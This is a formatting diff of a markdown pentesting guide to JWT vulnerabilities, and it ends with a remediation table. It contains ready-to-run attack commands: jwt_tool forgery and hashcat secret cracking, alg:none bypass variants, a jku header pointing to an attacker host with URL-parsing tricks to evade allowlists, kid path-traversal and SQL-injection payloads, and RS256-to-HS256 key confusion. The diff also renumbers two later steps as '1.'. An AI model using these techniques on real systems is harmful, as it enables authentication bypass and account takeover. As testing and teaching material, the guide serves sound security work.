@@ -73,6 +73,7 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 **Root cause:** Developer uses `decode()` instead of `verify()` (e.g., Node.js `jsonwebtoken` library). Signature is never checked.
 
 **Steps:**
+
 1. Intercept request with JWT in Caido Replay
 2. In **JSON Web Token** tab, modify payload claims (e.g., change `"sub"` to another username, set `"isAdmin": true`)
 3. Send request without re-signing — server accepts any signature
@@ -90,6 +91,7 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 **Root cause:** Server accepts unsigned ("unsecured") JWTs when `alg` is set to `none`.
 
 **Steps:**
+
 1. Base64url-decode JWT header
 2. Change `"alg"` to `"none"` (or obfuscated variant — see below)
 3. Re-encode header
@@ -97,6 +99,7 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 5. Send modified token
 
 **Obfuscated variants to try (filter bypass):**
+
 - `none`
 - `None`
 - `NONE`
@@ -105,6 +108,7 @@ python3 jwt_tool.py <JWT> -t https://target.example.com/api/v1/resource
 Payload must still be terminated with trailing dot even when signature is empty.
 
 **jwt_tool command:**
+
 ```bash
 python3 jwt_tool.py <JWT> -X a
 ```
@@ -114,11 +118,13 @@ python3 jwt_tool.py <JWT> -X a
 **Root cause:** Application uses guessable or default HMAC secret (HS256/HS384/HS512).
 
 **hashcat command:**
+
 ```bash
 hashcat -a 0 -m 16500 <jwt> /path/to/wordlist
 ```
 
 Output format on success:
+
 ```
 <jwt>:<identified-secret>
 ```
@@ -128,10 +134,12 @@ If running hashcat second time, add `--show` to display cached results.
 **Recommended wordlist:** [wallarm/jwt-secrets](https://github.com/wallarm/jwt-secrets/blob/master/jwt.secrets.list)
 
 **After cracking:**
+
 1. Modify payload claims as desired
 2. Re-sign token using recovered secret (Caido JWT Analyzer plugin → edit payload → re-sign with known secret)
 
 **jwt_tool command:**
+
 ```bash
 python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 ```
@@ -141,6 +149,7 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 **Root cause:** Server uses any public key embedded in token's `jwk` header parameter instead of validating against server-side allowlist.
 
 **Steps:**
+
 1. In Caido → **JWT Analyzer Keys** tab, generate new RSA key pair
 2. Send request with JWT to Caido Replay
 3. In **JSON Web Token** tab, modify payload as desired
@@ -150,6 +159,7 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 **What happens:** attacker's public key is embedded in `jwk` header; token is signed with attacker's private key. Misconfigured server trusts embedded key and verifies successfully.
 
 **Manual header structure:**
+
 ```json
 {
     "kid": "attacker-key-id",
@@ -169,8 +179,10 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
 **Root cause:** Server fetches JWK Set from URL in `jku` header parameter without restricting which domains are allowed.
 
 **Steps:**
+
 1. Generate RSA key pair (JWT Analyzer Keys tab in Caido)
 2. Host JWK Set file on attacker-controlled server:
+
     ```json
     {
         "keys": [
@@ -183,13 +195,17 @@ python3 jwt_tool.py <JWT> -C -d /path/to/wordlist
         ]
     }
     ```
+
 3. Set `jku` header in JWT to your URL:
+
     ```json
     { "alg": "RS256", "jku": "https://attacker.example.com/jwks.json", "kid": "<your key id>" }
     ```
+
 4. Sign token with your RSA private key and send
 
 **Bypass domain allowlist filters** using URL parsing tricks (same techniques as SSRF allowlist bypass):
+
 ```
 https://trusted.example.com@attacker.example.com/jwks.json
 https://attacker.example.com/trusted.example.com/../jwks.json
@@ -198,6 +214,7 @@ https://trusted.example.com.attacker.example.com/jwks.json
 ```
 
 **Common legitimate JWKS endpoints to probe:**
+
 ```
 /.well-known/jwks.json
 /jwks.json
@@ -206,6 +223,7 @@ https://trusted.example.com.attacker.example.com/jwks.json
 ```
 
 **jwt_tool command:**
+
 ```bash
 python3 jwt_tool.py <JWT> -X s -ju https://attacker.example.com/jwks.json
 ```
@@ -215,16 +233,20 @@ python3 jwt_tool.py <JWT> -X s -ju https://attacker.example.com/jwks.json
 **Root cause:** `kid` header value is used to look up key file on disk without sanitization, enabling directory traversal.
 
 **Steps:**
+
 1. Set `kid` to path traversal pointing to file with known or empty content:
+
     ```json
     { "kid": "../../dev/null", "alg": "HS256" }
     ```
+
 2. Sign JWT using **empty string** as HMAC secret (`/dev/null` returns empty bytes on read)
 3. Send forged token
 
 **Why `/dev/null` works:** It is present on all Linux systems and always returns empty byte string, making signing secret predictable (empty string `""`).
 
 **Other traversal targets to test:**
+
 ```
 ../../dev/null              # Linux — empty content, empty HMAC secret
 ../../proc/sys/kernel/ostype  # Linux — content is "Linux\n"
@@ -232,6 +254,7 @@ python3 jwt_tool.py <JWT> -X s -ju https://attacker.example.com/jwks.json
 ```
 
 **jwt_tool command:**
+
 ```bash
 python3 jwt_tool.py <JWT> -I -hc kid -hv "../../dev/null" -pc sub -pv administrator -S hs256 -p ""
 ```
@@ -241,6 +264,7 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "../../dev/null" -pc sub -pv administra
 **Root cause:** `kid` value is interpolated into SQL query used to retrieve verification key.
 
 **Payload example:**
+
 ```
 ' UNION SELECT 'attacker-secret' --
 ```
@@ -266,6 +290,7 @@ python3 jwt_tool.py <JWT> -I -hc kid -hv "' UNION SELECT 'mysecret' -- " -S hs25
 **Root cause:** Similar to `jwk` injection — server trusts self-signed certificate chain embedded in `x5c` header instead of validating against allowlist.
 
 `x5c` header contains base64-encoded X.509 certificate chain. Attacker can:
+
 1. Generate self-signed X.509 certificate
 2. Embed it in `x5c` header
 3. Sign JWT with matching private key
@@ -290,6 +315,7 @@ Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors `j
 **Steps:**
 
 1. **Obtain server's RSA public key.** Common sources:
+
    ```bash
    # From JWKS endpoint:
    curl https://target.example.com/.well-known/jwks.json
@@ -302,23 +328,27 @@ Relevant CVEs: CVE-2017-2800 (Go TLS), CVE-2018-2633 (Java). Approach mirrors `j
    ```
 
 2. **Convert public key to correct format** for use as HMAC secret:
- - In Caido JWT Analyzer plugin: import RSA public key → right-click → "Copy Public Key as PEM"
- - Create new Symmetric Key in JWT Analyzer plugin using PEM content as secret value
 
-3. **In Caido JWT Analyzer plugin:**
- - Convert server's RSA public key to symmetric key object
- - In Replay, edit JWT header: change `"alg"` from `"RS256"` to `"HS256"`
- - Modify payload claims as desired (e.g., `"isAdmin": true`)
- - Re-sign using symmetric key (which holds RSA public key bytes as its secret)
+- In Caido JWT Analyzer plugin: import RSA public key → right-click → "Copy Public Key as PEM"
+- Create new Symmetric Key in JWT Analyzer plugin using PEM content as secret value
 
-4. Send and verify server accepts token
+1. **In Caido JWT Analyzer plugin:**
+
+- Convert server's RSA public key to symmetric key object
+- In Replay, edit JWT header: change `"alg"` from `"RS256"` to `"HS256"`
+- Modify payload claims as desired (e.g., `"isAdmin": true`)
+- Re-sign using symmetric key (which holds RSA public key bytes as its secret)
+
+1. Send and verify server accepts token
 
 **jwt_tool command:**
+
 ```bash
 python3 jwt_tool.py <JWT> -X k -pk server_public.pem
 ```
 
 **Recovering public key from two tokens:**
+
 ```bash
 docker run -it ttervoort/jws2pubkey "JWT1" "JWT2" | tee pubkey.jwk
 # Convert JWK to PEM for jwt_tool:
@@ -369,6 +399,7 @@ Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsI
 **CONFIRM:** For each attack vector, test with modified payload that does not grant privilege (e.g., change `sub` to nonexistent user). If request succeeds, vulnerability is confirmed without triggering unauthorized access during testing.
 
 **EXPLOIT progression:**
+
 1. Identify JWT algorithm and structure
 2. Select applicable attack vector based on server behavior
 3. Modify payload to add `"isAdmin": true` or change `"sub"` to target account
@@ -376,6 +407,7 @@ Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiIsI
 5. Submit and observe response — successful exploitation returns data or functionality only available to claimed role/identity
 
 **POC structure:**
+
 ```
 CONFIRM: JWT with corrupted signature accepted → no verification
 MODIFY: Add "isAdmin":true to payload
@@ -387,7 +419,7 @@ DOCUMENT: Show before (403/non-admin data) and after (200/admin data) responses
 ## Remediation Reference
 
 | Issue | Fix |
-|-------|-----|
+| ------- | ----- |
 | Unverified signature | Always use `verify()`, never `decode()` alone |
 | `alg: none` accepted | Reject tokens where `alg` is `none`; enforce explicit algorithm allowlist |
 | Weak HMAC secret | Use cryptographically random secret of at least 256 bits |
